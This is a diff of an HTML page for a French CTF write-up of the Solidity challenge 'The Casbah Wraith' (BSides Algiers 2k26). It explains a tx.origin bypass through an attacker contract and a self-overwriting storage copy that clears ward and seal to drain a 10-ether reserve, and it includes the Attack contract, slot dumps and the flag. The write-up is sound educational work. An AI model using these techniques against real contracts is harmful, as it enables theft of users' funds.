@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>The Casbah Wraith</h1>
-      <p class="article-deck">Deux verrous Solidity à ouvrir : contournement de tx.origin via contrat attaquant, puis copie storage d’un tableau dynamique qui efface ward et seal pour vider la réserve.</p>
+      <p class="article-deck" data-lang-deck="fr">Deux verrous Solidity à ouvrir : contournement de tx.origin via contrat attaquant, puis copie storage d’un tableau dynamique qui efface ward et seal pour vider la réserve.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>We&#x27;re given two Solidity contracts, CasbahCrypt.sol and Setup.sol, along with a web portal that spins up a private Anvil instance per player behind a Proof-of-Work and exposes a /flag endpoint to call once the challenge is…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>11 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>14 min read</span>
         <span class="meta-item">challenge by <strong>0xkryvon</strong></span>
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#enonce">Énoncé</a></li><li><a href="#1-lecture-des-contrats-deux-verrous-a-ouvrir">1. Lecture des contrats : deux verrous à ouvrir</a><ul class="toc-list"><li><a href="#verrou-n1-une-soumission-reservee-au-joueur-mais-pas-directement">Verrou n°1 — une soumission réservée au joueur&hellip; mais pas directement</a></li><li><a href="#verrou-n2-il-faut-transformer-le-vrai-tombeau-en-tombeau-vide">Verrou n°2 — il faut transformer le vrai tombeau en tombeau « vide »</a></li></ul></li><li><a href="#2-comprendre-le-stockage-et-la-copie-qui-ecrase-la-source">2. Comprendre le stockage et la copie qui écrase la source</a><ul class="toc-list"><li><a href="#layout-de-stockage-de-casbahcrypt">Layout de stockage de CasbahCrypt</a></li><li><a href="#ce-que-fait-vraiment-_crypt-_cryptalcoveswing">Ce que fait vraiment _crypt = _crypt.alcoves[wing]</a></li><li><a href="#verification-locale-des-slots">Vérification locale des slots</a></li></ul></li><li><a href="#3-le-contrat-dattaque">3. Le contrat d&rsquo;attaque</a></li><li><a href="#4-le-portail-pow-lancement-et-execution">4. Le portail : PoW, lancement et exécution</a></li><li><a href="#5-flag">5. Flag</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li><li><a href="#fichiers">Fichiers</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#deux-verrous-avant-de-toucher-au-tresor">Deux verrous avant de toucher au trésor</a><ul class="toc-list"><li><a href="#le-statement-piege-par-txorigin">Le statement piégé par tx.origin</a></li><li><a href="#le-vrai-tombeau-nest-pas-vide">Le vrai tombeau n&rsquo;est pas vide</a></li></ul></li><li><a href="#comment-solidity-range-les-tombeaux-en-storage">Comment Solidity range les tombeaux en storage</a></li><li><a href="#la-copie-qui-se-mange-elle-meme">La copie qui se mange elle-même</a><ul class="toc-list"><li><a href="#enterwing1-descente-dans-laile-sud">enterWing(1) : descente dans l&rsquo;aile sud</a></li><li><a href="#exhume0-exhumation-du-vrai-tombeau">exhume(0) : exhumation du vrai tombeau</a></li><li><a href="#lire-les-slots-apres-lattaque">Lire les slots après l&rsquo;attaque</a></li></ul></li><li><a href="#le-contrat-dattaque">Le contrat d&rsquo;attaque</a></li><li><a href="#le-portail-le-pow-et-lexecution-complete">Le portail, le PoW et l&rsquo;exécution complète</a></li><li><a href="#le-script-de-resolution">Le script de résolution</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-two-locks-before-we-can-touch-the-treasure">Two locks before we can touch the treasure</a><ul class="toc-list"><li><a href="#en-the-statement-guarded-by-txorigin">The statement guarded by tx.origin</a></li><li><a href="#en-the-real-tomb-isnt-empty">The real tomb isn&rsquo;t empty</a></li></ul></li><li><a href="#en-how-solidity-lays-the-tombs-out-in-storage">How Solidity lays the tombs out in storage</a></li><li><a href="#en-the-copy-that-eats-its-own-source">The copy that eats its own source</a><ul class="toc-list"><li><a href="#en-enterwing1-descending-into-the-south-wing">enterWing(1): descending into the south wing</a></li><li><a href="#en-exhume0-exhuming-the-real-tomb">exhume(0): exhuming the real tomb</a></li><li><a href="#en-reading-the-slots-after-the-attack">Reading the slots after the attack</a></li></ul></li><li><a href="#en-the-attack-contract">The attack contract</a></li><li><a href="#en-the-portal-the-pow-and-the-full-run">The portal, the PoW and the full run</a></li><li><a href="#en-the-solve-script">The solve script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#enonce">Énoncé</a></li><li><a href="#1-lecture-des-contrats-deux-verrous-a-ouvrir">1. Lecture des contrats : deux verrous à ouvrir</a><ul class="toc-list"><li><a href="#verrou-n1-une-soumission-reservee-au-joueur-mais-pas-directement">Verrou n°1 — une soumission réservée au joueur&hellip; mais pas directement</a></li><li><a href="#verrou-n2-il-faut-transformer-le-vrai-tombeau-en-tombeau-vide">Verrou n°2 — il faut transformer le vrai tombeau en tombeau « vide »</a></li></ul></li><li><a href="#2-comprendre-le-stockage-et-la-copie-qui-ecrase-la-source">2. Comprendre le stockage et la copie qui écrase la source</a><ul class="toc-list"><li><a href="#layout-de-stockage-de-casbahcrypt">Layout de stockage de CasbahCrypt</a></li><li><a href="#ce-que-fait-vraiment-_crypt-_cryptalcoveswing">Ce que fait vraiment _crypt = _crypt.alcoves[wing]</a></li><li><a href="#verification-locale-des-slots">Vérification locale des slots</a></li></ul></li><li><a href="#3-le-contrat-dattaque">3. Le contrat d&rsquo;attaque</a></li><li><a href="#4-le-portail-pow-lancement-et-execution">4. Le portail : PoW, lancement et exécution</a></li><li><a href="#5-flag">5. Flag</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li><li><a href="#fichiers">Fichiers</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#deux-verrous-avant-de-toucher-au-tresor">Deux verrous avant de toucher au trésor</a><ul class="toc-list"><li><a href="#le-statement-piege-par-txorigin">Le statement piégé par tx.origin</a></li><li><a href="#le-vrai-tombeau-nest-pas-vide">Le vrai tombeau n&rsquo;est pas vide</a></li></ul></li><li><a href="#comment-solidity-range-les-tombeaux-en-storage">Comment Solidity range les tombeaux en storage</a></li><li><a href="#la-copie-qui-se-mange-elle-meme">La copie qui se mange elle-même</a><ul class="toc-list"><li><a href="#enterwing1-descente-dans-laile-sud">enterWing(1) : descente dans l&rsquo;aile sud</a></li><li><a href="#exhume0-exhumation-du-vrai-tombeau">exhume(0) : exhumation du vrai tombeau</a></li><li><a href="#lire-les-slots-apres-lattaque">Lire les slots après l&rsquo;attaque</a></li></ul></li><li><a href="#le-contrat-dattaque">Le contrat d&rsquo;attaque</a></li><li><a href="#le-portail-le-pow-et-lexecution-complete">Le portail, le PoW et l&rsquo;exécution complète</a></li><li><a href="#le-script-de-resolution">Le script de résolution</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-two-locks-before-we-can-touch-the-treasure">Two locks before we can touch the treasure</a><ul class="toc-list"><li><a href="#en-the-statement-guarded-by-txorigin">The statement guarded by tx.origin</a></li><li><a href="#en-the-real-tomb-isnt-empty">The real tomb isn&rsquo;t empty</a></li></ul></li><li><a href="#en-how-solidity-lays-the-tombs-out-in-storage">How Solidity lays the tombs out in storage</a></li><li><a href="#en-the-copy-that-eats-its-own-source">The copy that eats its own source</a><ul class="toc-list"><li><a href="#en-enterwing1-descending-into-the-south-wing">enterWing(1): descending into the south wing</a></li><li><a href="#en-exhume0-exhuming-the-real-tomb">exhume(0): exhuming the real tomb</a></li><li><a href="#en-reading-the-slots-after-the-attack">Reading the slots after the attack</a></li></ul></li><li><a href="#en-the-attack-contract">The attack contract</a></li><li><a href="#en-the-portal-the-pow-and-the-full-run">The portal, the PoW and the full run</a></li><li><a href="#en-the-solve-script">The solve script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,24 +111,24 @@
     <button class="flag-copy" type="button" data-copy="shellmates{TrUst_bYt3COD3_Not_coMp1LEr_Prom1Ses}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="enonce">Énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
-<p>Shellmates&rsquo; event reserve is locked inside an on-chain Casbah archive.<br>
+<p>Shellmates&rsquo; event reserve is locked inside an on-chain Casbah archive.
 Verify the archive&rsquo;s protections and recover the funds.</p>
 <ul>
 <li><a href="https://blockchain-casbah-wraith.challenges.bsides.shellmates.club/" target="_blank" rel="noopener noreferrer">Play</a></li>
 </ul>
 <p><strong>Author:</strong> 0xkryvon</p>
 </blockquote>
-<p>Deux contrats Solidity sont fournis : <code>CasbahCrypt.sol</code> et <code>Setup.sol</code>. Comme pour le challenge précédent (<code>The BSides Secret</code>), le portail web lance une instance Anvil privée par joueur, protégée par un Proof-of-Work, et expose un endpoint <code>/flag</code> à appeler une fois le contrat marqué résolu.</p>
-<p>Notre objectif est simple à énoncer : <strong>vider les 10 ether (<code>PRIZE_CHEST</code>) stockés dans <code>CasbahCrypt</code></strong>. Le contrat <code>Setup</code> considère le challenge résolu quand :</p>
+<p>On nous donne deux contrats Solidity, <code>CasbahCrypt.sol</code> et <code>Setup.sol</code>, et un portail web qui lance une instance Anvil privée par joueur, protégée par un Proof-of-Work, avec un endpoint <code>/flag</code> à appeler une fois le challenge résolu. Le fonctionnement du portail est le même que celui de <code>The BSides Secret</code>.</p>
+<p>L&rsquo;objectif est simple à énoncer : <strong>vider les 10 ether (<code>PRIZE_CHEST</code>) stockés dans <code>CasbahCrypt</code></strong>. Le contrat <code>Setup</code> considère le challenge comme résolu dès que :</p>
 <div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">function</span><span class="w"> </span><span class="nv">isSolved</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span>view<span class="w"> </span><span class="kt">returns</span><span class="w"> </span><span class="p">(</span><span class="kt">bool</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">return</span><span class="w"> </span><span class="kt">address</span><span class="p">(</span>TARGET<span class="p">).</span>balance<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="m m-Decimal">0</span><span class="p">;</span>
 <span class="p">}</span></code></pre></div>
-<h2 id="1-lecture-des-contrats-deux-verrous-a-ouvrir">1. Lecture des contrats : deux verrous à ouvrir</h2>
-<h3 id="verrou-n1-une-soumission-reservee-au-joueur-mais-pas-directement">Verrou n°1 — une soumission réservée au joueur&hellip; mais pas directement</h3>
-<p>Dans <code>CasbahCrypt.sol</code> :</p>
+<p>Le contrat <code>CasbahCrypt</code> est construit autour d&rsquo;une métaphore d&rsquo;archive et de tombeaux : un <code>Tomb</code> contient une épitaphe, un tableau dynamique d&rsquo;alcôves imbriquées, un <code>ward</code> et un <code>seal</code>. Le constructeur dépose les 10 ether, crée une racine avec deux ailes (nord et sud), chacune contenant deux alcôves, et marque les tombeaux avec <code>_seedTomb</code>, qui met <code>ward = 1</code> et calcule un <code>seal = keccak256(abi.encode(epitaph, 0xB51D35))</code>. Pour récupérer les fonds, il va falloir franchir deux protections successives.</p>
+<h2 id="deux-verrous-avant-de-toucher-au-tresor">Deux verrous avant de toucher au trésor</h2>
+<h3 id="le-statement-piege-par-txorigin">Le statement piégé par <code>tx.origin</code></h3>
+<p>Première barrière : impossible de descendre dans l&rsquo;arche tant que <code>_statementClosed</code> n&rsquo;est pas passé à <code>true</code>. Les fonctions concernées sont :</p>
 <div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">function</span><span class="w"> </span><span class="nv">submitStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">tx.origin</span><span class="w"> </span><span class="o">==</span><span class="w"> </span>guest<span class="p">,</span><span class="w"> </span><span class="s2">&quot;origin mismatch&quot;</span><span class="p">);</span>
 <span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">msg.sender</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span>guest<span class="p">,</span><span class="w"> </span><span class="s2">&quot;invalid submitter&quot;</span><span class="p">);</span>
@@ -143,28 +143,20 @@ Verify the archive&rsquo;s protections and recover the funds.</p>
 <span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="o">!</span>_statementClosed<span class="p">,</span><span class="w"> </span><span class="s2">&quot;statement closed&quot;</span><span class="p">);</span>
 
 <span class="w">    </span>_statementClosed<span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kt">true</span><span class="p">;</span>
-<span class="p">}</span>
-
-<span class="kt">function</span><span class="w"> </span><span class="nv">enterWing</span><span class="p">(</span><span class="kt">uint256</span><span class="w"> </span><span class="nv">wing</span><span class="p">)</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span><span class="p">{</span>
-<span class="w">    </span><span class="kt">require</span><span class="p">(</span>_statementClosed<span class="p">,</span><span class="w"> </span><span class="s2">&quot;statement unresolved&quot;</span><span class="p">);</span>
-<span class="w">    </span><span class="kt">require</span><span class="p">(</span>_descentStage<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="m m-Decimal">0</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;descent already started&quot;</span><span class="p">);</span>
-<span class="w">    </span><span class="kt">require</span><span class="p">(</span>wing<span class="w"> </span><span class="o">&lt;</span><span class="w"> </span>_crypt<span class="p">.</span>alcoves<span class="p">.</span>length<span class="p">,</span><span class="w"> </span><span class="s2">&quot;unknown wing&quot;</span><span class="p">);</span>
-<span class="w">    </span><span class="p">...</span>
 <span class="p">}</span></code></pre></div>
-<p>Pour pouvoir appeler <code>enterWing</code> et <code>exhume</code>, il faut d&rsquo;abord que <code>_statementClosed</code> vaille <code>true</code>.</p>
-<p><code>guest</code> est l&rsquo;adresse immuable du joueur (<code>playerAddress</code>), c&rsquo;est-à-dire notre wallet EOA. Les contraintes sont :</p>
+<p><code>guest</code> est l&rsquo;adresse immuable du joueur (<code>playerAddress</code>), c&rsquo;est-à-dire notre wallet EOA. Les contraintes se lisent ainsi :</p>
 <ul>
-<li><code>submitStatement</code> : <code>tx.origin == guest</code> <strong>et</strong> <code>msg.sender != guest</code> ;</li>
-<li><code>closeStatement</code> : <code>tx.origin == guest</code> <strong>et</strong> <code>msg.sender == _statementAuthor</code>.</li>
+<li><code>submitStatement</code> exige <code>tx.origin == guest</code> <strong>et</strong> <code>msg.sender != guest</code> ;</li>
+<li><code>closeStatement</code> exige <code>tx.origin == guest</code> <strong>et</strong> <code>msg.sender == _statementAuthor</code>.</li>
 </ul>
-<p>Autrement dit, l&rsquo;appel doit <strong>partir</strong> de notre wallet (pour que <code>tx.origin</code> soit notre adresse), mais <strong>arriver</strong> au contrat via un autre contrat (<code>msg.sender</code> différent de notre EOA). C&rsquo;est le classique piège de <code>tx.origin</code> : si le joueur appelle un contrat tiers, ce contrat peut agir sur <code>CasbahCrypt</code> avec <code>tx.origin == guest</code>.</p>
-<p>La solution est donc de déployer un petit contrat <code>Attack</code> depuis notre wallet, puis de faire en sorte que notre wallet appelle <code>Attack</code>, qui appelle lui-même <code>CasbahCrypt</code> :</p>
+<p>Autrement dit, l&rsquo;appel doit <strong>partir</strong> de notre wallet pour que <code>tx.origin</code> soit notre adresse, mais <strong>arriver</strong> au contrat via un autre contrat pour que <code>msg.sender</code> diffère de notre EOA. C&rsquo;est le piège classique de <code>tx.origin</code> : si le joueur appelle un contrat tiers, ce contrat peut agir sur <code>CasbahCrypt</code> tout en conservant <code>tx.origin == guest</code>.</p>
+<p>La solution est donc de déployer un petit contrat <code>Attack</code> depuis notre wallet, puis de faire appeler <code>Attack</code> par notre wallet. À l&rsquo;intérieur, <code>Attack</code> s&rsquo;adresse directement à <code>CasbahCrypt</code> :</p>
 <ol>
 <li><code>Attack</code> appelle <code>submitStatement()</code> → <code>tx.origin = joueur</code>, <code>msg.sender = Attack</code> → <code>_statementAuthor = Attack</code> ;</li>
 <li><code>Attack</code> appelle <code>closeStatement()</code> → <code>msg.sender = Attack == _statementAuthor</code> → <code>_statementClosed = true</code>.</li>
 </ol>
-<p>Les deux conditions sont satisfaites dans la même transaction.</p>
-<h3 id="verrou-n2-il-faut-transformer-le-vrai-tombeau-en-tombeau-vide">Verrou n°2 — il faut transformer le vrai tombeau en tombeau « vide »</h3>
+<p>Les deux conditions sont satisfaites dans la même transaction, sans jamais donner la main à notre EOA directement sur <code>CasbahCrypt</code>.</p>
+<h3 id="le-vrai-tombeau-nest-pas-vide">Le vrai tombeau n&rsquo;est pas vide</h3>
 <p>Une fois <code>_statementClosed</code> vrai, on peut descendre dans l&rsquo;arche :</p>
 <ul>
 <li><code>enterWing(wing)</code> copie l&rsquo;aile choisie dans <code>_crypt</code> (la racine) et passe <code>_descentStage</code> à 1 ;</li>
@@ -175,14 +167,13 @@ Verify the archive&rsquo;s protections and recover the funds.</p>
 <span class="kt">require</span><span class="p">(</span>_crypt<span class="p">.</span>seal<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="kt">bytes32</span><span class="p">(</span><span class="m m-Decimal">0</span><span class="p">),</span><span class="w"> </span><span class="s2">&quot;the seal remains&quot;</span><span class="p">);</span>
 
 <span class="p">(</span><span class="kt">bool</span><span class="w"> </span><span class="nv">success</span><span class="p">,</span><span class="w"> </span><span class="p">)</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kt">payable</span><span class="p">(</span>guest<span class="p">).</span>call<span class="p">{</span>value<span class="o">:</span><span class="w"> </span><span class="kt">address</span><span class="p">(</span><span class="kt">this</span><span class="p">).</span>balance<span class="p">}(</span><span class="s2">&quot;&quot;</span><span class="p">);</span></code></pre></div>
-<p>Le vrai tombeau est dans l&rsquo;aile sud (<code>wing = 1</code>), alcôve <code>0</code>. Son épitaphe est <code>keccak256("SHELLMATES_BSIDES_ALGIERS_CASBAH")</code>, mais son <code>ward</code> vaut <code>1</code> et son <code>seal</code> vaut <code>keccak256(abi.encode(epitaph, 0xB51D35))</code>, donc non nul. Aucune fonction du contrat ne permet de modifier directement ces champs…</p>
+<p>Le vrai tombeau est dans l&rsquo;aile sud (<code>wing = 1</code>), alcôve <code>0</code>. Son épitaphe vaut <code>keccak256("SHELLMATES_BSIDES_ALGIERS_CASBAH")</code>, mais son <code>ward</code> vaut <code>1</code> et son <code>seal</code> vaut <code>keccak256(abi.encode(epitaph, 0xB51D35))</code>, donc non nul. Aucune fonction du contrat ne permet de modifier directement ces champs…</p>
 <p>…sauf que <code>enterWing</code> et <code>exhume</code> font une <strong>copie de struct contenant un tableau dynamique</strong> :</p>
 <div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>_crypt<span class="w"> </span><span class="o">=</span><span class="w"> </span>_crypt<span class="p">.</span>alcoves<span class="p">[</span>wing<span class="p">];</span><span class="w">   </span><span class="c1">// enterWing</span>
 _crypt<span class="w"> </span><span class="o">=</span><span class="w"> </span>_crypt<span class="p">.</span>alcoves<span class="p">[</span>alcove<span class="p">];</span><span class="w"> </span><span class="c1">// exhume</span></code></pre></div>
-<p>La source de la copie est un élément situé <strong>à l&rsquo;intérieur</strong> du tableau destination. C&rsquo;est là que réside la faille : la copie profonde n&rsquo;est pas atomique, et les écritures dans la destination écrase la source en cours de route.</p>
-<h2 id="2-comprendre-le-stockage-et-la-copie-qui-ecrase-la-source">2. Comprendre le stockage et la copie qui écrase la source</h2>
-<h3 id="layout-de-stockage-de-casbahcrypt">Layout de stockage de <code>CasbahCrypt</code></h3>
-<p>Les variables se répartissent ainsi (les <code>immutable</code> ne prennent pas de slot) :</p>
+<p>La source de la copie est un élément situé <strong>à l&rsquo;intérieur</strong> du tableau destination. C&rsquo;est là que réside la faille : la copie profonde n&rsquo;est pas atomique, et les écritures dans la destination écrasent la source en cours de route. En l&rsquo;occurrence, c&rsquo;est exactement ce qu&rsquo;il faut pour que <code>ward</code> et <code>seal</code> finissent à zéro tout en gardant la bonne épitaphe.</p>
+<h2 id="comment-solidity-range-les-tombeaux-en-storage">Comment Solidity range les tombeaux en storage</h2>
+<p>Pour comprendre ce qui se passe pendant les copies, il faut poser le layout de stockage de <code>CasbahCrypt</code>. Les variables <code>immutable</code> ne prennent pas de slot. Le reste se répartit ainsi :</p>
 <ul>
 <li><strong>slot 0</strong> : <code>_statementAuthor</code> (20 octets) + <code>_statementClosed</code> (1 octet) + <code>_descentStage</code> (1 octet), tout est packé dans le même slot ;</li>
 <li><strong>slot 1</strong> : <code>_crypt.epitaph</code> ;</li>
@@ -203,18 +194,18 @@ _crypt<span class="w"> </span><span class="o">=</span><span class="w"> </span>_c
 <li>tombeau 0 (le vrai) : <code>C1 + 0 .. C1 + 3</code> = <code>[TRUE_EPITAPH, 0, 1, seal]</code> ;</li>
 <li>tombeau 1 (faux) : <code>C1 + 4 .. C1 + 7</code> = <code>[FALSE_SOUTH_B, 0, 1, seal]</code>.</li>
 </ul>
-<h3 id="ce-que-fait-vraiment-_crypt-_cryptalcoveswing">Ce que fait vraiment <code>_crypt = _crypt.alcoves[wing]</code></h3>
-<p>Pour une assignation storage → storage d&rsquo;un struct contenant un tableau dynamique, Solidity effectue une copie profonde, membre par membre. L&rsquo;ordre observé (et qui explique tout) est :</p>
+<p>Pour une assignation storage → storage d&rsquo;un struct contenant un tableau dynamique, Solidity effectue une copie profonde, membre par membre. L&rsquo;ordre observé, et qui explique tout, est le suivant :</p>
 <ol>
 <li><code>epitaph</code> ;</li>
 <li>le tableau dynamique <code>alcoves</code> (redimensionné, puis copié élément par élément — récursivement pour les <code>Tomb</code> imbriqués) ;</li>
 <li><code>ward</code> ;</li>
 <li><code>seal</code>.</li>
 </ol>
-<h4 id="enterwing1-descente-dans-laile-sud"><code>enterWing(1)</code> — descente dans l&rsquo;aile sud</h4>
-<p>On copie l&rsquo;aile sud (<code>B + 4</code>) dans la racine (<code>slots 1..4</code>) :</p>
+<h2 id="la-copie-qui-se-mange-elle-meme">La copie qui se mange elle-même</h2>
+<h3 id="enterwing1-descente-dans-laile-sud"><code>enterWing(1)</code> : descente dans l&rsquo;aile sud</h3>
+<p>On copie l&rsquo;aile sud (<code>B + 4</code>) dans la racine (<code>slots 1..4</code>).</p>
 <ol>
-<li><code>_crypt.epitaph = SOUTH_WING</code> (lu en <code>B + 4</code>).</li>
+<li><code>_crypt.epitaph = SOUTH_WING</code>, lu en <code>B + 4</code>.</li>
 <li>Le tableau <code>_crypt.alcoves</code> a déjà une longueur de 2, comme celui de l&rsquo;aile sud. La base des données reste donc <code>B</code>, et la boucle copie les deux feuilles depuis <code>C1</code> vers <code>B</code> :
    - la feuille 0 (<code>TRUE</code>, <code>ward = 1</code>, <code>seal</code> non nul) est copiée en <code>B + 0..3</code> ;
    - la feuille 1 (<code>FALSE_SOUTH_B</code>) est copiée en <code>B + 4..7</code>… <strong>ce qui écrase le descripteur de l&rsquo;aile sud lui-même</strong>, puisque celui-ci se trouve justement en <code>B + 4..7</code>.</li>
@@ -234,12 +225,12 @@ root.alcoves[0].seal    = 0x84b8f7...
 root.alcoves[1].epitaph = FALSE_SOUTH_B
 root.alcoves[1].ward    = 0
 root.alcoves[1].seal    = 0</code></pre></div>
-<h4 id="exhume0-exhumation-du-vrai-tombeau"><code>exhume(0)</code> — exhumation du vrai tombeau</h4>
-<p>On copie maintenant <code>_crypt.alcoves[0]</code> (le vrai tombeau, situé en <code>B + 0..3</code>) dans la racine :</p>
+<h3 id="exhume0-exhumation-du-vrai-tombeau"><code>exhume(0)</code> : exhumation du vrai tombeau</h3>
+<p>On copie maintenant <code>_crypt.alcoves[0]</code> (le vrai tombeau, situé en <code>B + 0..3</code>) dans la racine.</p>
 <ol>
-<li><code>_crypt.epitaph = source.epitaph</code> → la racine reçoit <code>TRUE_EPITAPH</code> (car <code>B + 0</code> est encore intact à ce moment).</li>
+<li><code>_crypt.epitaph = source.epitaph</code> → la racine reçoit <code>TRUE_EPITAPH</code>, car <code>B + 0</code> est encore intact à ce moment.</li>
 <li>On copie <code>source.alcoves</code> (longueur 0) dans <code>_crypt.alcoves</code> (longueur 2). Solidity doit donc <strong>réduire</strong> le tableau de 2 à 0. Pour cela, il met la longueur à 0 et <strong>efface les anciens éléments</strong> en mettant à zéro <code>B + 0 .. B + 7</code>.
-   - Problème : la source de la copie est justement <code>B + 0..3</code>. Le nettoyage efface donc <code>source.ward</code> (<code>B + 2</code>) et <code>source.seal</code> (<code>B + 3</code>) <strong>avant</strong> qu&rsquo;ils ne soient copiés !</li>
+   - Problème : la source de la copie est justement <code>B + 0..3</code>. Le nettoyage efface donc <code>source.ward</code> (<code>B + 2</code>) et <code>source.seal</code> (<code>B + 3</code>) <strong>avant</strong> qu&rsquo;ils ne soient copiés.</li>
 <li><code>_crypt.ward = source.ward</code> → lit <code>B + 2</code>, désormais <code>0</code>.</li>
 <li><code>_crypt.seal = source.seal</code> → lit <code>B + 3</code>, désormais <code>0</code>.</li>
 </ol>
@@ -248,7 +239,7 @@ root.alcoves[1].seal    = 0</code></pre></div>
 _crypt.ward    = 0
 _crypt.seal    = 0</code></pre></div>
 <p>Les trois <code>require</code> passent, et le contrat envoie tout son solde (<code>10 ether</code>) à <code>guest</code>, c&rsquo;est-à-dire à notre wallet. <code>Setup.isSolved()</code> renvoie alors <code>true</code>.</p>
-<h3 id="verification-locale-des-slots">Vérification locale des slots</h3>
+<h3 id="lire-les-slots-apres-lattaque">Lire les slots après l&rsquo;attaque</h3>
 <p>Avec Anvil et Forge, on peut déployer <code>Setup</code> avec 10 ether et observer les slots du contrat cible (slots 0 à 4) :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>--- initial
 slot 0: 0x0000...0000   (auteur bool uint8 à 0)
@@ -271,7 +262,7 @@ slot 2: 0x0000...0000
 slot 3: 0x0000...0000
 slot 4: 0x0000...0000</code></pre></div>
 <p>Et <code>isSolved()</code> passe à <code>true</code>, avec <code>balance = 0</code>.</p>
-<h2 id="3-le-contrat-dattaque">3. Le contrat d&rsquo;attaque</h2>
+<h2 id="le-contrat-dattaque">Le contrat d&rsquo;attaque</h2>
 <p>Le contrat complet est fourni dans <code>challenges/blockchain/the-casbah-wraith/exploit/Attack.sol</code> :</p>
 <div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>interface<span class="w"> </span>ICasbahCrypt<span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">submitStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="p">;</span>
@@ -301,8 +292,8 @@ slot 4: 0x0000...0000</code></pre></div>
 <span class="w">        </span>target<span class="p">.</span>exhume<span class="p">(</span><span class="m m-Decimal">0</span><span class="p">);</span>
 <span class="w">    </span><span class="p">}</span>
 <span class="p">}</span></code></pre></div>
-<p>Tout tient dans une seule transaction <code>exploit()</code> envoyée depuis le wallet joueur.</p>
-<h2 id="4-le-portail-pow-lancement-et-execution">4. Le portail : PoW, lancement et exécution</h2>
+<p>Tout tient dans une seule transaction <code>exploit()</code> envoyée depuis le wallet joueur. Le <code>require(msg.sender == owner)</code> évite simplement qu&rsquo;un tiers vienne déclencher l&rsquo;exploit à notre place avant nous ; le <code>owner</code> enregistré est le wallet qui déploie <code>Attack</code>, donc bien notre joueur.</p>
+<h2 id="le-portail-le-pow-et-lexecution-complete">Le portail, le PoW et l&rsquo;exécution complète</h2>
 <p>Le portail <code>https://blockchain-casbah-wraith.challenges.bsides.shellmates.club/</code> fonctionne comme celui de <code>The BSides Secret</code> :</p>
 <ul>
 <li><code>GET /challenge</code> renvoie <code>{"challenge":"s.&lt;d_b64&gt;.&lt;x_b64&gt;"}</code> ;</li>
